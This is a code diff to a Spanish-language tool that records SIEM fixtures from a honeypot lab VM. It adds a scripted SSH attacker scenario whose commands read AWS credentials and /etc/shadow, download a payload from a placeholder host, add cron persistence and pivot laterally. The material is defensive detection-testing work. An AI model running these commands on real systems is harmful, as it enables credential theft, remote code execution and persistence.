@@ -9,6 +9,7 @@ escribir el evento que la regla espera.  Esto arranca la VM, ejecuta escenarios 
   sondeo      `dave cpuevade.exe`: un PE de la personalidad Windows que lee el TSC y consulta CPUID (kind 30)
   forkbomb    `fork-bomb` del operador: la antidos lo pone en nivel 2 (kind 15, 22)
   ssh         un atacante por SSH: reconocimiento y lectura del señuelo (kind 12)
+  atacante    un atacante por SSH con un playbook realista: credenciales, descarga de una carga util, persistencia en cron y pivote lateral (kinds 4, 12, 23, 27)
   fantasma    un proceso de nivel 2 que NO es la shell interactiva hace fork(): el hijo es un fantasma (kind 31, synth)
 
 Usage: tools/siem-record.py --bin host/sothostd/target/release/sothostd --profile host/profiles/lab.toml --out host/siem/fixtures [--only fantasma,...]
@@ -115,6 +116,13 @@ def main():
                 if evs: rec.last = evs[-1]["unmapped"]["sotos"]["seq"]
                 probes = [(e["unmapped"]["probe_rdtsc"], e["unmapped"]["probe_cpuid"]) for e in evs if e["unmapped"]["sot_kind"] == 30]
                 info(f"$ {cmd:34s} -> {len(evs):3d} eventos {kinds(evs)} sondeos={probes}")
+                if os.environ.get("EXPLORE_DETAIL"):                  # el DETALLE de lo que no es ruido: de ahi salen los IoC
+                    for e in evs:
+                        k = e["unmapped"]["sot_kind"]
+                        if k in (0, 1, 3, 19, 25, 26): continue
+                        f = e.get("file", {}).get("path"); dst = e.get("dst_endpoint"); src = e.get("src_endpoint"); q = e.get("query", {}).get("hostname")
+                        extra = {x: e["unmapped"][x] for x in ("old", "new", "target", "landed", "contained", "synth", "honeytoken") if x in e["unmapped"]}
+                        print(f"        k={k:2d} pid={e['actor']['process']['pid']} conn={e['unmapped']['conn_id']} file={f!r} dst={dst} src={src} dns={q!r} {extra or ''} {e.get('finding_info',{}).get('title','')}", flush=True)
             return 0
         if a.explore:
             rec.settle(); evs0 = export_lines(state, inst); rec.last = evs0[-1]["unmapped"]["sotos"]["seq"] if evs0 else 0
@@ -156,6 +164,17 @@ def main():
                 hs.run(c, timeout=30)
             hs.close(); hs = None
             rec.cut("ssh")
+        if want("atacante"):
+            # El playbook de un atacante de verdad.  El pivote va AL FINAL: cambia la persona de la sesion (ssh deploy@10.0.4.12 aterriza en el segundo senuelo).  203.0.113.50 es una
+            # direccion de DOCUMENTACION (RFC 5737): infraestructura de atacante ficticia, segura para publicar en MISP.
+            time.sleep(8)                                    # el senuelo sirve UN shell por vez: que se libere el de la sesion anterior
+            hs = HoneySession(ssh_port)
+            assert hs.open(), "no abrio la sesion SSH del atacante"
+            for c in ("id", "uname -a", "cat /root/.aws/credentials", "cat /etc/shadow", "nslookup evil-c2.example.net", "wget http://203.0.113.50/payload.sh -O /tmp/p.sh", "chmod +x /tmp/p.sh",
+                      'echo "* * * * * root /tmp/p.sh" >> /etc/crontab', "ssh deploy@10.0.4.12 id"):
+                hs.run(c, timeout=40)
+            hs.close(); hs = None
+            rec.cut("atacante")
         if only and "forkbomb" in only:                    # opcional: no lo necesita ninguna regla y, tras el resto, la VM ya no tiene ranuras para arrancarlo
             op("fork-bomb", 14); rec.cut("forkbomb")
     finally:
